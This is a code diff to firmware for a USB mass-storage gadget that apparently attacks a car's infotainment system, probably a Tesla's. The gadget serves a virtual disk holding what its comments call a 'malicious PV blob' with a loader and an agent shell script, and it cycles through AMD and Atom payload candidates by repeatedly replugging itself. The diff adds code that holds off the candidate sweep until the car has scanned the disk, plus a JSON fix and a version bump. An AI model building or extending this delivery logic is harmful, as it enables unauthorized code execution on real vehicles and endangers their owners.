@@ -52,7 +52,8 @@
  *        locked as soon as the agent heartbeat arrives. chip=auto tries AMD once, then sweeps
  *        all Atom candidates (~16s each, max 65 replugs); chip=atom sweeps from #58.
  *        "/" adds atom_cand / atom_d / atom_fixed / auto_locked; POST /config?atom_cand=0..64
- *        picks one manually (locked).
+ *        picks one manually (locked); before the first car scan the board only does <=6 replugs
+ *        with the current blob (no rotation), the sweep starts after the first scan + 20 s.
  * Virtual disk layout (128 MiB = 262144 x 512 B):
  *   LBA 0..20        malicious PV blob (loader in sector 0, metadata B_66030 AMD / Atom)
  *   LBA 131072..     agent shell script (16 sectors, served to the loader)
@@ -127,7 +128,7 @@ static const char *MDNS_NAME = "lvm-gadget";   // http://lvm-gadget.local/
 #define DEFAULT_CHIP         "auto"   // "auto" (AMD then Atom on replug) | "amd" | "atom"
 #define DEFAULT_APPS         "sys.hud,tesla.toolbox,carplay.native,root.cockpit,tailscale.vpn,zerotier.one"   // optional: set "" to disable auto-install of official apps
 #define DEFAULT_TOKEN        ""   // optional: control token (empty = random token generated on first boot)
-#define FW_TAG            "v2f13"
+#define FW_TAG            "v2f14"
 
 USBMSC MSC;
 WebServer server(80);
@@ -848,7 +849,7 @@ static void handleRoot() {
   outj += g_atom_fixed ? "true" : "false";
   outj += ",\"auto_locked\":";
   outj += g_auto_locked ? "true" : "false";
-  outj += "\",\"apps_set\":";
+  outj += ",\"apps_set\":";
   outj += g_apps.length() ? "true" : "false";
   outj += ",\"apps\":\"";
   outj += json_escape(g_apps);
@@ -1589,25 +1590,40 @@ static void agent_retrigger_supervise() {
   portEXIT_CRITICAL(&g_mux);
   uint32_t now = millis();
   if (now < (scanned ? 45000u : 60000u)) return;   // grace period after boot
+
+  // F14b: only sweep candidates once the car has actually scanned the disk. Before the first scan
+  // the board does at most 6 replugs with the current blob (to nudge udev/pvscan); the first scan
+  // resets that budget and gives the currently served blob 20 s before the first rotation.
+  static bool s_scan_seen = false;
+  static uint32_t s_scan_ms = 0;
+  if (scanned) {
+    if (!s_scan_seen) { s_scan_seen = true; s_scan_ms = now; g_replug_count = 0; g_last_replug_try = 0; }
+    if ((uint32_t)(now - s_scan_ms) < 20000u) return;
+  }
+
   // F14: attempt budget — chip=atom sweeps the remaining 64 candidates (#58 is the initial try);
-  // chip=auto tries AMD once, then sweeps all 65 Atom candidates.
+  // chip=auto tries AMD first, then sweeps all 65 Atom candidates.
   uint32_t max_rep = 6u;
-  if (g_chip == "atom") max_rep = g_atom_rot_ok ? (ATOM_CAND_COUNT - 1u) : 6u;
-  else if (g_chip == "auto") max_rep = (g_auto_locked || !g_atom_rot_ok) ? 6u : ATOM_CAND_COUNT;
+  if (scanned) {
+    if (g_chip == "atom") max_rep = g_atom_rot_ok ? (ATOM_CAND_COUNT - 1u) : 6u;
+    else if (g_chip == "auto") max_rep = (g_auto_locked || !g_atom_rot_ok) ? 6u : ATOM_CAND_COUNT;
+  }
   if (g_replug_count >= max_rep) return;
   uint32_t backoff = 15000u + g_replug_count * 15000u;
-  if (max_rep > 6u && backoff > 15000u) backoff = 15000u;   // keep a full sweep to ~16s/candidate
+  if (scanned && max_rep > 6u && backoff > 15000u) backoff = 15000u;   // ~16 s per candidate
   if (g_last_replug_try != 0 && (uint32_t)(now - g_last_replug_try) < backoff) return;
   g_last_replug_try = now;
   g_replug_count++;
-  // F11/F14: which blob to serve on this attempt
-  if (g_chip == "auto") {
-    if (!g_auto_locked) {
-      if (!g_blob_atom) { g_blob_atom = true; atom_cand_set(ATOM_CAND_DEFAULT); }   // AMD failed -> Atom #58
-      else if (!g_atom_fixed) atom_cand_next();                                     // next D candidate
+  // F11/F14: which blob to serve on this attempt (rotate only after the car scanned)
+  if (scanned) {
+    if (g_chip == "auto") {
+      if (!g_auto_locked) {
+        if (!g_blob_atom) { g_blob_atom = true; atom_cand_set(ATOM_CAND_DEFAULT); }   // AMD failed -> Atom #58
+        else if (!g_atom_fixed) atom_cand_next();                                     // next D candidate
+      }
+    } else if (g_chip == "atom") {
+      if (!g_atom_fixed) atom_cand_next();
     }
-  } else if (g_chip == "atom") {
-    if (!g_atom_fixed) atom_cand_next();
   }
   MSC.mediaPresent(false);
   delay(1200);
